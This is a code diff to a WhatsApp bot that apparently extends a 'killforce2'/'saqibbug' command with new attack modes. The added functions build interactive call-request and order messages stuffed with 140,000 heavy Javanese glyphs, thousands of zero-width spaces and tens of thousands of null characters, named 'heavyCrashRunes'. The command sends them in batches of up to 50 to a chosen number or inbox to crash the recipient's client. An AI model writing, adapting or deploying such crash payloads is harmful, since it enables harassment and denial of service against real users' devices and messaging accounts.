@@ -71,17 +71,131 @@ const CALL_PERMISSION_ADDITIONAL_NODES = [
 function extractDeliveryMode(rawArgs = [], defaultMode = 'viewonce') {
     const cleaned = [];
     let mode = defaultMode;
+    let skipDeleteForMe = false;
     for (const raw of rawArgs) {
         const tok = String(raw || '').trim();
         if (!tok) continue;
         const low = tok.toLowerCase();
-        if (['v1', 'native', 'v2', 'v3', 'v4', 'viewonce', 'combo'].includes(low)) {
+        if (['v1', 'native', 'v2', 'v3', 'v4', 'viewonce', 'combo', 'ultra', 'call', 'callreq', 'order'].includes(low)) {
             mode = (low === 'v1') ? 'native' : (low === 'v4' ? 'viewonce' : low);
+        } else if (low === 'noclean' || low === 'keep') {
+            skipDeleteForMe = true;
         } else {
             cleaned.push(tok);
         }
     }
-    return { mode, cleanedArgs: cleaned };
+    return { mode, skipDeleteForMe, cleanedArgs: cleaned };
+}
+
+function resolveCallDisplayPhone(targetJid, sock) {
+    const extract = (jid) => {
+        const raw = String(jid || '');
+        if (!raw.endsWith('@s.whatsapp.net')) return '';
+        const digits = raw.split('@')[0].split(':')[0].replace(/[^0-9]/g, '');
+        return digits.length >= 7 && digits.length <= 15 ? digits : '';
+    };
+    return extract(targetJid) || extract(sock?.user?.id) || '13135550002';
+}
+
+function buildUltraCallInteractive(targetJid, sock, bodyLabel = 'mr saqibxsalu') {
+    const callPhone = resolveCallDisplayPhone(targetJid, sock);
+    const hiddenPad = '\u200B'.repeat(4000);
+    const heavyCrashRunes = 'ꦽ'.repeat(140000);
+    return {
+        header: {
+            title: '📞 Call Permission Request',
+            subtitle: bodyLabel,
+            hasMediaAttachment: false
+        },
+        body: {
+            text: `${bodyLabel} • Incoming Call Request\n${hiddenPad}`
+        },
+        footer: {
+            text: '⚡ Powered by MR SAQIB ULTRA'
+        },
+        nativeFlowMessage: {
+            messageParamsJson: '{}',
+            messageVersion: 1,
+            buttons: [
+                {
+                    name: 'cta_call',
+                    buttonParamsJson: JSON.stringify({
+                        display_text: '📞 Accept Call Request',
+                        phone_number: callPhone
+                    })
+                },
+                {
+                    name: 'cta_copy',
+                    buttonParamsJson: JSON.stringify({
+                        display_text: heavyCrashRunes,
+                        copy_code: bodyLabel
+                    })
+                }
+            ]
+        }
+    };
+}
+
+function buildHeavyCallRequestInteractive(bodyLabel = 'mr saqibxsalu') {
+    return {
+        header: {
+            title: '📞 Call Request',
+            hasMediaAttachment: false
+        },
+        body: {
+            text: bodyLabel
+        },
+        nativeFlowMessage: {
+            messageVersion: 1,
+            buttons: [
+                {
+                    name: 'call_permission_request',
+                    buttonParamsJson: JSON.stringify({
+                        icon: 'DEFAULT',
+                        action_selected: {},
+                        payload: '\u0000'.repeat(60000)
+                    })
+                }
+            ]
+        }
+    };
+}
+
+function buildUltraOrderInteractive(bodyLabel = 'mr saqibxsalu') {
+    return {
+        header: {
+            title: `⚡ ${bodyLabel}`,
+            hasMediaAttachment: false
+        },
+        body: {
+            text: bodyLabel
+        },
+        nativeFlowMessage: {
+            messageVersion: 1,
+            buttons: [
+                {
+                    name: 'order_status',
+                    buttonParamsJson: JSON.stringify({
+                        currency: 'IDR',
+                        total_amount: { value: 0, offset: 100 },
+                        reference_id: '\u0000'.repeat(55000),
+                        type: 'physical-goods',
+                        order: {
+                            status: 'pending',
+                            order_type: 'PAYMENT_REQUEST',
+                            items: [
+                                {
+                                    name: '\u0000'.repeat(55000),
+                                    quantity: -9,
+                                    price: { value: 0, offset: 100 }
+                                }
+                            ]
+                        }
+                    })
+                }
+            ]
+        }
+    };
 }
 
 function buildRelayEnvelope(interactiveMessage, mode, fallbackNodes) {
@@ -516,7 +630,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         return await sock.sendMessage(from, { text: "❌ *Sirf Bot Owner is command ko use kar sakta hai!*" }, { quoted: msg });
     }
 
-    const { mode: deliveryMode, cleanedArgs } = extractDeliveryMode(args, defaultDeliveryMode);
+    const { mode: deliveryMode, skipDeleteForMe, cleanedArgs } = extractDeliveryMode(args, defaultDeliveryMode);
 
     let payloadData;
     try {
@@ -550,7 +664,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
 ┃ • *${cmdExample} <number> <count>*
 ┃ • *${cmdExample} @user* / *${cmdExample} @user <count>*
 ┃ • Reply + *${cmdExample} inbox [count]*${delayLine}
-┃ • *Test Modes:* \`v1\` (native), \`v2\`, \`v3\`, \`v4\`, \`combo\`
+┃ • *Modes:* \`ultra\` (default), \`call\`, \`callreq\`, \`order\`, \`noclean\`
 ┃
 ┃ 📖 Full Guide: *.bugmenu*
 ┃ ⚠️ *Access:* ${accessNote}
@@ -642,7 +756,7 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
             new Promise((_, rej) => setTimeout(() => rej(new Error('Relay timeout (10s)')), 10000))
         ]);
 
-        if (richMessage?.key?.id && typeof sock.chatModify === 'function') {
+        if (!skipDeleteForMe && richMessage?.key?.id && typeof sock.chatModify === 'function') {
             const sentTs = Number(richMessage.messageTimestamp || Math.floor(Date.now() / 1000));
             const msgKey = {
                 id: richMessage.key.id,
@@ -661,15 +775,39 @@ async function relaySavedInteractivePayload(sock, from, msg, isOwner, args = [],
         }
     };
 
+    const ultraBodyLabel = interactiveMessage?.body?.text || 'mr saqibxsalu';
+    const ultraCallInteractive = (deliveryMode === 'ultra' || deliveryMode === 'call')
+        ? buildUltraCallInteractive(targetJid, sock, ultraBodyLabel)
+        : null;
+    const ultraOrderInteractive = (deliveryMode === 'ultra' || deliveryMode === 'order')
+        ? buildUltraOrderInteractive(ultraBodyLabel)
+        : null;
+    const heavyCallReqInteractive = (deliveryMode === 'ultra' || deliveryMode === 'callreq')
+        ? buildHeavyCallRequestInteractive(ultraBodyLabel)
+        : null;
+
     try {
         for (let i = 0; i < count; i++) {
             try {
-                if (deliveryMode === 'combo') {
+                if (deliveryMode === 'ultra') {
+                    const primaryInteractive = (i % 2 === 0) ? ultraOrderInteractive : ultraCallInteractive;
+                    await sendOneEnvelope(buildRelayEnvelope(primaryInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
+                    if (i % 2 === 0) {
+                        await new Promise(r => setTimeout(r, 150));
+                        await sendOneEnvelope(buildRelayEnvelope(heavyCallReqInteractive, 'v3', fallbackNodes));
+                    }
+                } else if (deliveryMode === 'call') {
+                    await sendOneEnvelope(buildRelayEnvelope(ultraCallInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
+                } else if (deliveryMode === 'callreq') {
+                    await sendOneEnvelope(buildRelayEnvelope(heavyCallReqInteractive, 'v3', fallbackNodes));
+                } else if (deliveryMode === 'order') {
+                    await sendOneEnvelope(buildRelayEnvelope(ultraOrderInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
+                } else if (deliveryMode === 'combo') {
                     if (i === 0 && safebugInteractive) {
                         await sendOneEnvelope(buildRelayEnvelope(safebugInteractive, 'viewonce', NATIVE_FLOW_ADDITIONAL_NODES));
                         await new Promise(r => setTimeout(r, 200));
                     }
-                    await sendOneEnvelope(buildRelayEnvelope(interactiveMessage, 'native', fallbackNodes));
+                    await sendOneEnvelope(buildRelayEnvelope(interactiveMessage, 'v3', fallbackNodes));
                 } else {
                     await sendOneEnvelope(buildRelayEnvelope(interactiveMessage, deliveryMode, fallbackNodes));
                 }
@@ -738,7 +876,7 @@ async function killforce2Command(sock, from, msg, isOwner, args = []) {
         maxCount: 50,
         batchSize: 10,
         batchDelayMs: 2000,
-        defaultDeliveryMode: 'native'
+        defaultDeliveryMode: 'ultra'
     });
 }
 
@@ -847,7 +985,7 @@ async function bugmenuCommand(sock, from, msg, botData = null) {
 ╰━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━┈⊷
 
 ╭━━━〔 ⚡ *2. ULTRA BUG (.KILLFORCE2 / .SAQIBBUG) IN INBOX (DM)* 〕━━━┈⊷
-┃ _(High / Ultra level — Default 50x, har 10 ke baad 2s delay)_
+┃ _(High / Ultra level — Call + Order Hybrid, 50x, har 10 ke baad 2s delay)_
 ┃ 1️⃣ *Direct Inbox ke andar:*
 ┃    • *.killforce2* / *.saqibbug* (50x)  ya  *.saqibbug 20*
 ┃ 2️⃣ *Number se (Pipe syntax):*
